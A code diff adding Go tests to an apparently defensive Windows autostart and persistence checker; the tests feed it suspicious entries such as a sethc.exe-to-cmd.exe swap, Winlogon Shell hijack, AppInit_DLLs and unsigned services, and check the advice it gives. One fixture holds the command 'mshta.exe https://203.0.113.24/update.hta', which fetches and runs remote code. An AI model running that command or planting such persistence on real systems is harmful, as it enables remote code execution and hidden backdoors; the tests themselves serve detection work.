@@ -222,6 +222,77 @@ func TestObjectWithSpaces(t *testing.T) {
 	}
 }
 
+// An entry can have cmd.exe of Windows in it and still be a backdoor. So nothing may say that a known maker is
+// enough, or that somebody should delete the file.
+func TestDoAboutPlaces(t *testing.T) {
+	signs, err := handbook.LoadSigns(os.DirFS("../.."))
+	if err != nil {
+		t.Fatal(err)
+	}
+	wrong := []string{"probably normal", "website of its maker", "remove it", "delete it"}
+	with := func(s Start, signed Signed) Start { s.Signed = signed; return s }
+	for name, s := range map[string]Start{
+		"before the login":   readInstead("sethc.exe", "sethc.exe", "cmd.exe", testPaths),
+		"nobody signed it":   with(readAfter("a.exe", `C:\Tools\b.exe`, testPaths), Unsigned),
+		"a temporary file":   readInstead("a.exe", "a.exe", `C:\Windows\Temp\b.exe`, testPaths),
+		"from the downloads": readAfter("a.exe", `C:\Users\Sara\Downloads\b.exe`, testPaths),
+		"a script in WMI":    {Way: WayScript, Name: "x", Command: "Set a = 1"},
+		"Winlogon":           readLogin("HKLM", "Shell", `C:\Windows\System32\cmd.exe`, testPaths)[0],
+		"AppInit_DLLs":       readAppInit("HKLM", `C:\a.dll`, false, testPaths)[0],
+		"a service":          with(Start{Way: WayService, Name: "x", Program: `C:\Users\Sara\a.exe`}, Unsigned),
+	} {
+		found := s.Judge(signs)
+		if len(found) != 1 {
+			t.Errorf("%s: got %+v", name, found)
+			continue
+		}
+		file := Program{Name: "cmd.exe", Warnings: []Warning{{ID: "x", Title: "X"}}}
+		for what, do := range map[string]string{
+			"guard":           found[0].Do,
+			"a scan":          Found{Starts: []Start{s}, Reasons: found}.Do(nil),
+			"a scan, a file":  Found{Starts: []Start{s}, Reasons: found, Program: &file}.Do(nil),
+			"a scan, it runs": Found{Parts: []PartID{PartRunning}, Starts: []Start{s}, Reasons: found, Program: &file}.Do(nil),
+		} {
+			if !strings.HasPrefix(do, "1. Don't delete anything yet. ") || !strings.Contains(do, "who knows computers well") {
+				t.Errorf("%s, %s: got\n%s", name, what, do)
+			}
+			for _, w := range wrong {
+				if strings.Contains(do, w) {
+					t.Errorf("%s, %s: it says %q in\n%s", name, what, w, do)
+				}
+			}
+		}
+	}
+	// A program that starts as usual keeps its text, and malware its own steps.
+	if found := (Start{Name: "x", Program: `C:\Windows\Temp\b.exe`}).Judge(signs); len(found) != 1 || found[0].Do != doUnknown {
+		t.Errorf("a usual program: got %+v", found)
+	}
+	s := readInstead("a.exe", "a.exe", `C:\Windows\Temp\b.exe`, testPaths)
+	malware := Found{Reasons: s.Judge(signs), Program: &Program{Name: "b.exe", File: s.Program, Scan: Scan{Looked: true, Found: true}}}
+	if do := malware.Do(nil); do != malware.Program.Do() {
+		t.Errorf("malware: got\n%s", do)
+	}
+}
+
+// The signs of the handbook send people to the Task Manager, but it doesn't have these entries.
+func TestSignInAnotherPlace(t *testing.T) {
+	signs, err := handbook.LoadSigns(os.DirFS("../.."))
+	if err != nil {
+		t.Fatal(err)
+	}
+	s := Start{Name: "x", Command: "mshta.exe https://203.0.113.24/update.hta"}
+	for _, way := range []Way{WayItself, WayService, WayEvent, WayLogin} {
+		s.Way = way
+		found := s.Judge(signs)
+		if len(found) != 1 || found[0].Sign == nil {
+			t.Fatalf("%d: got %+v", way, found)
+		}
+		if has := strings.HasSuffix(found[0].Do, "\n\n"+doOtherPlace); has != (way != WayItself) || !strings.HasPrefix(found[0].Do, found[0].Sign.Do) {
+			t.Errorf("%d: got\n%s", way, found[0].Do)
+		}
+	}
+}
+
 func TestConsumers(t *testing.T) {
 	got := readConsumers(`root\subscription`, []consumer{
 		{Class: "NTEventLogEventConsumer", Name: "SCM Event Log Consumer"},
